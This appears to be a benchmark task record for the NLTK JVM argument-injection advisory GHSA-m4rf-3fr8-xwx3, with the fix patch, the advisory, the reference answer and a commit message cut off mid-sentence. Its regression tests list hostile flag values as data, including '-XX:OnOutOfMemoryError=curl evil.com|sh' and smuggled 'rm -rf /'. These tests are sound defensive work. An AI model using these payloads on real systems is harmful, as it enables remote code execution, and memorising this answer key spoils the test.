@@ -1,0 +1,235 @@
+{
+  "id": "GHSA-m4rf-3fr8-xwx3",
+  "aliases": [
+    "CVE-2026-79675",
+    "PYSEC-2026-3749"
+  ],
+  "cwes": [
+    "CWE-88"
+  ],
+  "severity": "CRITICAL",
+  "package": "nltk",
+  "repo": {
+    "owner": "nltk",
+    "name": "nltk",
+    "url": "https://github.com/nltk/nltk"
+  },
+  "base_commit": "5f39cb391eda689af5c8de5e3a8e758776c9c9dd",
+  "fix_commit": "8fa9650b6009aacfdebbc33d2a08d32c0858ea6c",
+  "python_requires": ">=3.10",
+  "changed_source_files": [
+    "nltk/internals.py"
+  ],
+  "changed_test_files": [
+    "nltk/test/unit/test_java_per_call_options_security.py",
+    "nltk/test/unit/test_stanford_java_wrappers.py"
+  ],
+  "source_patch": "diff --git a/nltk/internals.py b/nltk/internals.py\nindex 9aed90f..8b2c354 100644\n--- a/nltk/internals.py\n+++ b/nltk/internals.py\n@@ -28,9 +28,25 @@ _java_options = []\n \n # Allowlist of safe JVM tuning flags for NLTK's Java wrapper.\n # Anything not matching is rejected to prevent argument injection\n-# (CVE-2026-12841, CWE-88).  An allowlist is used rather than a\n-# denylist so that -jar, @argfile, and future dangerous flags are\n-# blocked without needing to be enumerated explicitly.\n+# (CVE-2026-12841, CWE-88).  A minimal allowlist is used rather than a denylist so\n+# that -jar, @argfile, -XX:OnError=<cmd>, and *future* dangerous flags are blocked\n+# without needing to be enumerated (OWASP / SEI CERT IDS07-J both prefer this).\n+#\n+# What NLTK's wrappers (Stanford tagger/parser/tokenizer/segmenter, CoreNLP,\n+# MaltParser) and the Stanford CoreNLP documentation actually pass is: heap/stack\n+# sizing (-Xmx/-mx/-Xms/-Xss), -verbose, -server/-client, and (on JDK 9-11)\n+# ``--add-modules java.se.ee``. So exactly those are allowed.\n+#\n+# Deliberately NOT allowlisted, because they are unnecessary for NLTK/CoreNLP and\n+# proven dangerous:\n+#   * ``-XX:`` -- ``-XX:OnError=`` / ``-XX:OnOutOfMemoryError=`` are executed by\n+#     the JVM as shell commands (verified: an OOM ran the injected command), and\n+#     others write files or unlock restricted options.\n+#   * ``-D`` system properties -- e.g. ``-Djava.ext.dirs`` (RCE on JDK<=8),\n+#     ``-Djava.rmi.server.codebase`` / JNDI trust props. CoreNLP sets encoding via\n+#     its own ``-encoding`` *program* argument, not ``-Dfile.encoding``.\n+# An application that genuinely needs one of these passes it through the explicit\n+# ``trusted_raw_options`` escape hatch (see ``java()``), taking responsibility.\n _SAFE_JVM_PREFIXES = (\n     \"-xmx\",  # max heap size:   -Xmx512m\n     \"-mx\",  # max heap (legacy alias of -Xmx, used by Stanford/CoreNLP): -mx2g\n@@ -43,23 +59,64 @@ _SAFE_JVM_PREFIXES = (\n     \"-xcomp\",  # compile-only mode\n     \"-xmixed\",  # mixed mode (JVM default)\n     \"-verbose\",  # diagnostic output: -verbose:gc\n-    \"-xx:\",  # advanced tuning:  -XX:+UseG1GC\n )\n \n _SAFE_JVM_EXACT = frozenset({\"-server\", \"-client\"})\n \n+# ``--add-modules <module-list>`` is required by CoreNLP on JDK 9-11 (a CoreNLP\n+# dependency uses the JAXB module dropped from the default set). The value is a\n+# comma-separated list of module names -- it names JDK modules, and because\n+# ``--module-path`` / ``-p`` is NOT allowlisted it cannot point at attacker code.\n+# Restrict the value to a plain module-list shape so nothing else rides through.\n+_MODULE_LIST_RE = re.compile(r\"\\A[A-Za-z0-9_.,-]+\\Z\")\n+\n+# Every flag the allowlist accepts (heap/stack sizing, -verbose, -server/-client,\n+# --add-modules) is a single simple token; none contains whitespace or a shell\n+# metacharacter. Rejecting those characters is therefore a free, name-agnostic\n+# defense-in-depth layer (it has no false positives now that -D, whose values may\n+# legitimately contain them, is not accepted): e.g. a malformed ``-Xmx512m ; rm``\n+# token cannot ride through on the ``-xmx`` prefix.\n+_UNSAFE_OPTION_CHARS = frozenset(\" \\t\\r\\n;|&$`<>(){}[]*?!'\\\"\\\\\")\n+\n \n def _validate_java_options(options):\n     \"\"\"\n-    Raise ValueError if *options* contains JVM flags that can change\n-    the executed program, load agents, or expand argument files.\n-\n-    Uses an allowlist of safe JVM memory/tuning flags that NLTK's Java\n-    wrapper is known to need.  This is intentionally stricter than a\n-    denylist so that -jar, @argfile, and future dangerous flags are\n-    rejected without needing to be enumerated (CVE-2026-12841, CWE-88).\n+    Raise ValueError if *options* contains JVM flags that can change the\n+    executed program, run a command, load agents, or expand argument files.\n+\n+    Uses a minimal allowlist of exactly the flags NLTK's Java wrappers and the\n+    Stanford CoreNLP documentation use (heap/stack sizing, -verbose,\n+    -server/-client, and ``--add-modules``). This is intentionally stricter than\n+    a denylist so that -jar, @argfile, ``-XX:OnError=<cmd>``, dangerous ``-D``\n+    system properties, and future dangerous flags are all rejected without\n+    needing to be enumerated (CVE-2026-12841, CWE-88). Applications needing an\n+    unlisted flag use ``java(..., trusted_raw_options=[...])``.\n     \"\"\"\n-    for flag in options:\n+    opts = list(options)\n+    i = 0\n+    while i < len(opts):\n+        flag = opts[i]\n+\n+        # A JVM flag is a non-empty string; anything else cannot be reasoned\n+        # about safely, so reject it rather than call .lower() on it.\n+        if not isinstance(flag, str) or not flag:\n+            raise ValueError(\n+                f\"java_options contains an invalid (non-string or empty) entry: \"\n+                f\"{flag!r} (CVE-2026-12841, CWE-88).\"\n+            )\n+\n+        # Shape guard: no legitimate allowed flag contains whitespace, a control\n+        # character, or a shell metacharacter; reject any that does.\n+        if any(\n+            c.isspace() or ord(c) < 0x20 or ord(c) == 0x7F or c in _UNSAFE_OPTION_CHARS\n+            for c in flag\n+        ):\n+            raise ValueError(\n+                f\"java_options contains whitespace, a control character, or a \"\n+                f\"shell metacharacter, which a valid JVM flag never does: \"\n+                f\"{flag!r} (CVE-2026-12841, CWE-88).\"\n+            )\n+\n         n = flag.lower()\n \n         # @argfile references are expanded by the Java launcher before\n@@ -70,21 +127,38 @@ def _validate_java_options(options):\n                 f\"reference: {flag!r} (CVE-2026-12841, CWE-88).\"\n             )\n \n-        # Allow -Dkey=value system properties. The prefix is always\n-        # uppercase -D in valid usage; check the original flag.\n-        if flag.startswith(\"-D\") and \"=\" in flag:\n+        # --add-modules <modules>  (two tokens) or  --add-modules=<modules>.\n+        if n == \"--add-modules\":\n+            mods = opts[i + 1] if i + 1 < len(opts) else None\n+            if not isinstance(mods, str) or not _MODULE_LIST_RE.match(mods):\n+                raise ValueError(\n+                    f\"--add-modules must be followed by a plain module list, got \"\n+                    f\"{mods!r} (CVE-2026-12841, CWE-88).\"\n+                )\n+            i += 2\n+            continue\n+        if n.startswith(\"--add-modules=\"):\n+            if not _MODULE_LIST_RE.match(flag.split(\"=\", 1)[1]):\n+                raise ValueError(\n+                    f\"--add-modules has a non-module-list value: {flag!r} \"\n+                    \"(CVE-2026-12841, CWE-88).\"\n+                )\n+            i += 1\n             continue\n \n         if n in _SAFE_JVM_EXACT:\n+            i += 1\n             continue\n \n         if n.startswith(_SAFE_JVM_PREFIXES):\n+            i += 1\n             continue\n \n         raise ValueError(\n             f\"java_options contains a disallowed JVM/launcher flag: {flag!r}. \"\n-            \"Only JVM memory-tuning and safe runtime flags are permitted \"\n-            \"(CVE-2026-12841, CWE-88).\"\n+            \"Only JVM memory/stack tuning, -verbose, -server/-client and \"\n+            \"--add-modules are permitted; pass anything else through \"\n+            \"java(trusted_raw_options=...) (CVE-2026-12841, CWE-88).\"\n         )\n \n \n@@ -132,6 +206,7 @@ def java(\n     blocking=True,\n     *,\n     options=None,\n+    trusted_raw_options=None,\n ):\n     \"\"\"\n     Execute the given java command, by opening a subprocess that calls\n@@ -209,11 +284,24 @@ def java(\n     cmd = list(cmd)\n     cmd = [\"-cp\", classpath] + cmd\n     if options is None:\n-        java_options = _java_options\n+        java_options = list(_java_options)\n     else:\n         if isinstance(options, str):\n             options = options.split()\n         java_options = list(options)\n+        # Per-call options reach subprocess.Popen directly, so they must be\n+        # validated too -- config_java() alone is not enough (CVE-2026-12841,\n+        # CWE-88). Without this a caller-supplied -javaagent / -agentlib /\n+        # @argfile flag would be injected into the JVM command line.\n+        _validate_java_options(java_options)\n+    # Escape hatch: options the caller vouches for are appended WITHOUT\n+    # validation. Use only for flags NLTK's allowlist rejects but you need and\n+    # trust (e.g. a specific ``-XX:`` GC tuning flag) -- never route untrusted\n+    # input here (CVE-2026-12841, CWE-88).\n+    if trusted_raw_options:\n+        if isinstance(trusted_raw_options, str):\n+            trusted_raw_options = trusted_raw_options.split()\n+        java_options = java_options + list(trusted_raw_options)\n     cmd = [_java_bin] + java_options + cmd\n \n     # Call java via a subprocess\n",
+  "test_patch": "diff --git a/nltk/test/unit/test_java_per_call_options_security.py b/nltk/test/unit/test_java_per_call_options_security.py\nnew file mode 100644\nindex 0000000..b27cdda\n--- /dev/null\n+++ b/nltk/test/unit/test_java_per_call_options_security.py\n@@ -0,0 +1,116 @@\n+\"\"\"\n+Regression test for GHSA-m4rf (incomplete fix of CVE-2026-12841, CWE-88).\n+\n+Two defects are covered:\n+\n+1. ``config_java()`` validated the *global* java options, but ``java()``'s\n+   per-call ``options`` parameter reached ``subprocess.Popen`` without\n+   validation, so a caller could inject a dangerous JVM flag on any\n+   Stanford/CoreNLP wrapper call. ``java()`` now validates per-call options too.\n+\n+2. The validator itself blanket-allowed the ``-XX:`` prefix (``-XX:OnError=`` /\n+   ``-XX:OnOutOfMemoryError=`` are executed as shell commands by the JVM) and all\n+   ``-D`` system properties (e.g. ``-Djava.ext.dirs``). It is now a minimal\n+   allowlist of exactly what NLTK and the Stanford CoreNLP docs use: heap/stack\n+   sizing, ``-verbose``, ``-server``/``-client`` and ``--add-modules``. Anything\n+   else (including ``-XX:`` and ``-D``) is rejected; a caller that vouches for an\n+   unlisted flag passes it via ``java(trusted_raw_options=...)``.\n+\"\"\"\n+\n+import pytest\n+\n+from nltk import internals\n+\n+\n+@pytest.fixture\n+def stub_java_bin(monkeypatch):\n+    # Avoid config_java()'s binary search so the call reaches option validation.\n+    monkeypatch.setattr(internals, \"_java_bin\", \"/usr/bin/java\")\n+    monkeypatch.setattr(internals, \"_java_options\", [])\n+\n+\n+DANGEROUS = [\n+    # program-changing / agent / argfile flags\n+    [\"-javaagent:/tmp/evil.jar\"],\n+    [\"-agentlib:jdwp=transport=dt_socket\"],\n+    [\"-agentpath:/tmp/evil.so\"],\n+    \"-Xrunjdwp:transport=dt_socket,server=y\",\n+    [\"@/tmp/argfile\"],\n+    [\"-jar\", \"/tmp/evil.jar\"],\n+    # -XX: command-execution flags (JVM runs these on error / OOM) -- verified\n+    # live: -XX:OnOutOfMemoryError executed the injected command.\n+    [\"-XX:OnError=touch /tmp/pwned\"],\n+    [\"-XX:OnOutOfMemoryError=curl evil.com|sh\"],\n+    [\"-XX:OnError=/bin/reboot\"],\n+    [\"-XX:onerror=reboot\"],\n+    [\"-XX:+UnlockDiagnosticVMOptions\"],\n+    [\"-XX:ErrorFile=/tmp/e\"],\n+    [\"-XX:ParallelGCThreads=1\"],  # even a benign -XX: is rejected (use escape hatch)\n+    # -D system properties: not needed by NLTK/CoreNLP and can load code.\n+    [\"-Dfile.encoding=UTF-8\"],\n+    [\"-Djava.ext.dirs=/tmp/evil\"],\n+    [\"-Djava.rmi.server.codebase=http://evil/\"],\n+    [\"-Djava.system.class.loader=Evil\"],\n+    # module path could point at attacker code (only --add-modules is allowed)\n+    [\"--module-path=/tmp/evil\"],\n+    [\"-p\", \"/tmp/evil\"],\n+    # --add-modules with a non-module-list value (shell metachars / path)\n+    [\"--add-modules\", \"java.se.ee; rm -rf /\"],\n+    [\"--add-modules\", \"/etc/passwd\"],\n+    [\"--add-modules=;id\"],\n+    # whitespace / control / shell-metachar smuggling on an allowed prefix\n+    [\"-Xmx512m ; rm -rf /\"],\n+    [\"-Xmx$(id)\"],\n+    [\"-verbose:gc\\n-XX:OnError=x\"],\n+    [\"-Xmx512m\\x00-XX:OnError=id\"],\n+]\n+\n+\n+@pytest.mark.parametrize(\"opts\", DANGEROUS)\n+def test_java_per_call_options_reject_injection(stub_java_bin, opts):\n+    \"\"\"Per-call dangerous JVM flags must be refused before Popen runs.\"\"\"\n+    with pytest.raises(ValueError):\n+        internals.java([\"SomeMainClass\"], classpath=\".\", options=opts)\n+\n+\n+SAFE = [\n+    # heap / stack sizing -- everything NLTK's wrappers and CoreNLP docs pass\n+    [\"-Xmx512m\"],\n+    [\"-mx4g\"],\n+    [\"-mx2g\"],\n+    [\"-mx1000m\"],\n+    [\"-mx20m\"],\n+    [\"-Xmx1024m\"],\n+    [\"-Xms128m\"],\n+    [\"-Xss4m\"],\n+    [\"-server\"],\n+    [\"-client\"],\n+    [\"-verbose:gc\"],\n+    # --add-modules java.se.ee is required by CoreNLP on JDK 9-11 (both forms)\n+    [\"--add-modules\", \"java.se.ee\"],\n+    [\"--add-modules=java.se.ee,java.xml.bind\"],\n+]\n+\n+\n+@pytest.mark.parametrize(\"opts\", SAFE)\n+def test_java_per_call_options_allow_safe(stub_java_bin, opts):\n+    \"\"\"The minimal allowlist must accept every flag NLTK and CoreNLP actually\n+    use. (validate directly; the subsequent Popen would fail on the stub bin.)\"\"\"\n+    internals._validate_java_options(opts)\n+\n+\n+def test_trusted_raw_options_bypass_validation_but_default_path_does_not(\n+    stub_java_bin,\n+):\n+    \"\"\"The escape hatch appends caller-vouched flags without validation, while the\n+    ordinary ``options`` path still rejects the same flag.\"\"\"\n+    # options= is validated -> rejected\n+    with pytest.raises(ValueError):\n+        internals.java([\"Main\"], classpath=\".\", options=[\"-XX:ParallelGCThreads=1\"])\n+    # trusted_raw_options is NOT validated: it reaches the command (the call then\n+    # fails at the stub java binary, not at the security gate).\n+    with pytest.raises(Exception) as exc:\n+        internals.java(\n+            [\"Main\"], classpath=\".\", trusted_raw_options=[\"-XX:ParallelGCThreads=1\"]\n+        )\n+    assert not isinstance(exc.value, ValueError)\ndiff --git a/nltk/test/unit/test_stanford_java_wrappers.py b/nltk/test/unit/test_stanford_java_wrappers.py\nindex 692ef29..0bbe0a2 100644\n--- a/nltk/test/unit/test_stanford_java_wrappers.py\n+++ b/nltk/test/unit/test_stanford_java_wrappers.py\n@@ -34,13 +34,13 @@ def test_java_call_options_do_not_mutate_global_java_options(monkeypatch):\n         classpath=(\"example.jar\",),\n         stdout=\"pipe\",\n         stderr=\"pipe\",\n-        options=\"-XmxLOCAL -Dexample=true\",\n+        options=\"-XmxLOCAL -verbose:gc\",\n     )\n \n     assert captured[\"cmd\"] == [\n         \"java\",\n         \"-XmxLOCAL\",\n-        \"-Dexample=true\",\n+        \"-verbose:gc\",\n         \"-cp\",\n         \"example.jar\",\n         \"Main\",\n",
+  "summary": "NLTK: JVM argument injection bypass via per-call options in the NLTK Stanford wrappers (incomplete fix of CVE-2026-12841)",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `nltk` has a security vulnerability (CWE-88). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "unit.test_java_per_call_options_security::test_java_per_call_options_allow_safe[opts11]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_allow_safe[opts12]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[-Xrunjdwp:transport=dt_socket,server=y]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts0]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts10]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts11]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts12]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts13]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts14]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts15]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts16]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts17]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts18]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts19]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts1]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts20]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts21]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts22]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts23]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts24]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts2]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts4]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts5]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts6]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts7]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts8]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts9]",
+    "unit.test_java_per_call_options_security::test_trusted_raw_options_bypass_validation_but_default_path_does_not"
+  ],
+  "p2p_tests": [
+    "unit.test_java_per_call_options_security::test_java_per_call_options_allow_safe[opts0]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_allow_safe[opts10]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_allow_safe[opts1]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_allow_safe[opts2]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_allow_safe[opts3]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_allow_safe[opts4]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_allow_safe[opts5]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_allow_safe[opts6]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_allow_safe[opts7]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_allow_safe[opts8]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_allow_safe[opts9]",
+    "unit.test_java_per_call_options_security::test_java_per_call_options_reject_injection[opts25]",
+    "unit.test_stanford_java_wrappers::test_java_call_options_do_not_mutate_global_java_options",
+    "unit.test_stanford_java_wrappers::test_stanford_parser_cleans_temp_file_when_java_raises",
+    "unit.test_stanford_java_wrappers::test_stanford_segmenter_cleans_temp_file_when_execute_raises",
+    "unit.test_stanford_java_wrappers::test_stanford_tagger_cleans_temp_file_when_java_raises",
+    "unit.test_stanford_java_wrappers::test_stanford_tokenizer_cleans_temp_file_when_java_raises",
+    "unit.test_stanford_java_wrappers::test_stanford_tokenizer_preserves_java_error_when_cleanup_also_fails",
+    "unit.test_stanford_java_wrappers::test_stanford_tokenizer_raises_unlink_error_after_java_success"
+  ],
+  "test_files": [
+    "nltk/test/unit/test_java_per_call_options_security.py",
+    "nltk/test/unit/test_stanford_java_wrappers.py"
+  ],
+  "python": "3.10",
+  "n_before_pass": 19,
+  "n_after_pass": 47,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "astroid==4.3.4",
+    "backports.asyncio.runner==1.2.0",
+    "cachetools==7.3.1",
+    "certifi==2026.10.23",
+    "charset-normalizer==3.5.2",
+    "click==8.5.1",
+    "cloudpickle==3.1.2",
+    "colorama==0.4.6",
+    "coverage==7.16.2",
+    "defusedxml==0.7.1",
+    "dill==0.4.1",
+    "distlib==0.4.4",
+    "exceptiongroup==1.3.1",
+    "filelock==4.1.0",
+    "freezegun==1.5.5",
+    "idna==3.20",
+    "iniconfig==2.3.1",
+    "isort==9.0.2",
+    "joblib==1.6.0",
+    "mccabe==0.7.0",
+    "mock==5.2.0",
+    "mypy_extensions==1.2.0",
+    "nose==1.3.7",
+    "packaging==26.3",
+    "pip==23.0.1",
+    "platformdirs==4.12.4",
+    "pluggy==1.7.0",
+    "Pygments==2.21.0",
+    "pylint==4.1.3",
+    "pyproject-api==1.11.4",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-cov==7.1.0",
+    "pytest-mock==3.17.0",
+    "python-dateutil==3.0.0",
+    "python-discovery==1.9.5",
+    "PyYAML==6.0.3",
+    "regex==2026.9.29",
+    "requests==2.34.2",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "setuptools==79.0.1",
+    "six==1.17.0",
+    "tomli==2.5.0",
+    "tomli_w==1.2.0",
+    "tomlkit==0.15.2",
+    "tox==4.65.0",
+    "tqdm==4.70.1",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.8.0",
+    "virtualenv==21.15.6",
+    "wheel==0.46.3"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-m4rf-3fr8-xwx3",
+      "summary": "NLTK: JVM argument injection bypass via per-call options in the NLTK Stanford wrappers (incomplete fix of CVE-2026-12841)",
+      "details": "## Vulnerability\n\nThe fix for CVE-2026-12841 (CWE-88, JVM argument injection) added `_validate_java_options()` to block dangerous JVM flags such as `-agentlib`, `-agentpath`, `-javaagent`, `-Xrunjdwp`, and `@argfile` references. However, the validation is only applied when setting global options via `config_java()`. The `java()` function's per-call `options` parameter -- added by PR #3683 (CVE-2026-12615 fix) -- passes options directly to `subprocess.Popen` without calling `_validate_java_options()`.\n\nAll four Stanford Java wrapper classes accept user-supplied `java_options` and route them through the unvalidated per-call path, bypassing the CVE-2026-12841 fix entirely.\n\n## Root Cause\n\nIn `nltk/internals.py`, the `java()` function (line 128) accepts an `options` keyword argument. When `options` is not None, it is converted to a list and prepended to the JVM command (lines 211-217) without any validation:\n\n```python\n# nltk/internals.py, lines 211-217 (HEAD)\nif options is None:\n    java_options = _java_options       # validated by config_java()\nelse:\n    if isinstance(options, str):\n        options = options.split()\n    java_options = list(options)       # NO validation\ncmd = [_java_bin] + java_options + cmd\n```\n\nCompare with `config_java()` (line 92) which does validate:\n\n```python\n# nltk/internals.py, lines 122-123\n_validate_java_options(options)\n_java_options[:] = options\n```\n\nThe four affected wrapper classes store user-supplied `java_options` without validation and pass them through the unvalidated per-call path:\n\n1. `GenericStanfordParser` (`nltk/parse/stanford.py`): constructor parameter at line 39, stored at line 78, passed at lines 247 and 256\n2. `StanfordTagger` (`nltk/tag/stanford.py`): constructor parameter at line 51, stored at line 79, passed at line 118\n3. `StanfordTokenizer` (`nltk/tokenize/stanford.py`): constructor parameter at line 43, stored at line 66, passed at line 109\n4. `StanfordSegmenter` (`nltk/tokenize/stanford_segmenter.py`): constructor parameter at line 68, stored at line 117, passed at line 337\n\n## Proof of Concept\n\n```python\nfrom nltk.internals import config_java, java, _validate_java_options\n\n# 1. The global config_java() path correctly blocks dangerous flags:\ntry:\n    config_java(options=[\"-agentpath:/tmp/evil.so\"])\nexcept ValueError as e:\n    print(f\"config_java blocked: {e}\")   # blocked as expected\n\n# 2. The per-call options path does NOT block them:\n# (Would execute if Java were installed)\n# java([\"SomeClass\"], classpath=\".\", options=[\"-agentpath:/tmp/evil.so\"])\n# This passes \"-agentpath:/tmp/evil.so\" directly to subprocess.Popen\n\n# 3. Stanford wrapper classes pass through without validation:\n# from nltk.parse.stanford import StanfordParser\n# parser = StanfordParser(java_options=\"-agentpath:/tmp/evil.so\")\n# parser.parse(...)  # dangerous flag reaches JVM\n\n# Verify the gap directly:\ndangerous_opts = [\"-agentpath:/tmp/evil.so\"]\ntry:\n    _validate_java_options(dangerous_opts)\n    print(\"Would have been caught\")\nexcept ValueError:\n    print(\"Correctly rejected by _validate_java_options()\")\n\n# But java() itself never calls _validate_java_options():\nimport inspect\nsource = inspect.getsource(java)\nassert \"_validate_java_options\" not in source, \"java() does not validate options\"\nprint(\"Confirmed: java() does not call _validate_java_options()\")\n```\n\n## Impact\n\nAn attacker who controls the `java_options` parameter to any NLTK Stanford wrapper class can inject arbitrary JVM flags, including:\n\n- `-agentpath:/path/to/malicious.so` -- loads a native agent, achieving arbitrary code execution\n- `-javaagent:/path/to/malicious.jar` -- loads a Java agent for bytecode manipulation\n- `-agentlib:jdwp=transport=dt_socket,server=y,address=*:5005` -- enables remote debugging, allowing remote code execution\n- `@/path/to/argfile` -- expands an argument file, which can smuggle any of the above\n\nThis is exploitable in scenarios where NLTK is deployed as a service and `java_options` is derived from user input, configuration files, or environment variables. The PR #3647 commit message explicitly states the fix was intended to cover \"StanfordSegmenter, and GenericStanfordParser\" but the implementation only validates in `config_java()`.\n\n## Suggested Fix\n\nAdd `_validate_java_options()` to the `java()` function's per-call options handling:\n\n```python\n# nltk/internals.py, in the java() function\nif options is None:\n    java_options = _java_options\nelse:\n    if isinstance(options, str):\n        options = options.split()\n    java_options = list(options)\n    _validate_java_options(java_options)   # ADD THIS LINE\ncmd = [_java_bin] + java_options + cmd\n```\n\nThis single-line addition closes the bypass for all four Stanford wrapper classes and any future callers of `java(options=...)`.\n\n### AI tooling\n\nAI assistance was used for the code audit and for drafting this report. The finding were manually verified against the project's source at the location cited above before reporting it, and the severity and impact assessment are the reporters.",
+      "aliases": [
+        "CVE-2026-79675",
+        "PYSEC-2026-3749"
+      ],
+      "published": "2026-09-01T20:38:22Z",
+      "modified": "2026-09-10T03:51:15.444696867Z",
+      "severity": "CRITICAL",
+      "cwe_ids": [
+        "CWE-88"
+      ],
+      "affected": [
+        {
+          "package": "nltk",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "3.10.3"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/nltk/nltk/security/advisories/GHSA-m4rf-3fr8-xwx3"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-79675"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/nltk/nltk/commit/8fa9650b6009aacfdebbc33d2a08d32c0858ea6c"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/nltk/nltk"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/nltk/nltk/releases/tag/v3.10.3"
+        },
+        {
+          "type": "WEB",
+          "url": "https://www.vulncheck.com/advisories/nltk-before-jvm-argument-injection-via-per-call-options"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-m4rf-3fr8-xwx3",
+      "related_advisories": [
+        {
+          "id": "PYSEC-2026-3749",
+          "summary": "",
+          "details": "NLTK before 3.10.3 fails to validate JVM options passed through the per-call options parameter in the java() function, allowing attackers to inject dangerous JVM flags. Attackers can supply malicious options like -agentpath, -javaagent, or @argfile to Stanford wrapper classes to achieve arbitrary code execution.",
+          "source": "https://api.osv.dev/v1/vulns/PYSEC-2026-3749"
+        }
+      ],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "8fa9650b6009aacfdebbc33d2a08d32c0858ea6c",
+      "authored_at": "2026-08-10T23:06:04-04:00",
+      "committed_at": "2026-08-11T00:04:28-04:00",
+      "message": "fix(security): validate per-call java() options and replace the -XX:/-D allowlist with a minimal one (CWE-88)\n\nTwo defects in the JVM-argument-injection defense (CVE-2026-12841, GHSA-m4rf):\n\n1. java()'s per-call `options` parameter built its option list and passed it to\n   subprocess.Popen WITHOUT calling _validate_java_options(); only the global\n   options set via config_java() were validated. Every Stanford/CoreNLP wrapper\n   routes through java(), so a single call could inject a JVM flag.\n\n2. _validate_java_options() itself was bypassable: it blanket-allowed the whole\n   `-XX:` prefix and all `-D` system properties. `-XX:OnError=<cmd>` and\n   `-XX:OnOutOfMemoryError=<cmd>` are executed as shell commands by the JVM --\n   verified live here: an OOM ran the injected command -- so `-XX:OnError=touch\n   /tmp/x` was accepted (RCE by allowlist). `-D` properties such as\n   -Djava.ext.dirs (RCE on JDK<=8), -Djava.rmi.server.codebase and JNDI/SSL\n   trust props are equally unnecessary and dangerous.\n\nFix: per-call options are now validated too, and the allowlist is reduced to\nexactly what NLTK and Stanford CoreNLP actually use, established by evidence\nrather than guessing:\n\n  - Grepped every NLTK Java wrapper (Stanford tagger/parser/tokenizer/segmenter,\n    CoreNLP, MaltParser): they pass only heap flags.\n  - Read the CoreNLP command-line / memory-time / server docs: memory sizing,\n    `--add-modules java.se.ee` on JDK 9-11 (a JAXB dependency), and an optional\n    -XX: GC-tuning flag; encoding is set via CoreNLP's own -encoding *program*\n    argument, not -Dfile.encoding.\n\nSo the allowlist is now: -Xmx/-mx/-Xms/-Xss heap-stack sizing, -verbose,\n-server/-client, and `--add-modules <module-list>` (value restricted to a plain\nmodule-name list; --module-path/-p stays rejected so it cannot point at attacker\ncode). A name-agnostic shape guard still rejects whitespace / control chars /\nshell metacharacters, now with no false positives since -D values are no longer\naccepted. `-XX:` and `-D` are dropped entirely -- OWASP and SEI CERT IDS07-J\nboth prefer a restricted allowlist to enumerating dangerous flags, so -jar,\n@argfile, -XX:OnError, dangerous -D and any future dangerous flag are rejected\nwithout needing to be listed.\n\nAdding `--add-modules` also fixes a pre-existing bug: the old validator rejected\nit, silently breaking CoreNLP on JDK 9-11.\n\nEscape hatch: an application that genuinely needs an unlisted flag (e.g. a\nspecific -XX: GC-tuning flag) passes it via java(..., trusted_raw_options=[...]),\nwhich appends it unvalidated -- taking explicit responsibility. Untrusted input\nmust never be routed there; the default `options` path stays validated.\n\nNote: ekaf's in-flight branch hotfix-3742 reworks java() but adds no\n_validate_java_options call inside it (0 calls) -- this validation must be\npreserved through that merge.\n\nVerified end-to-end against a real JVM 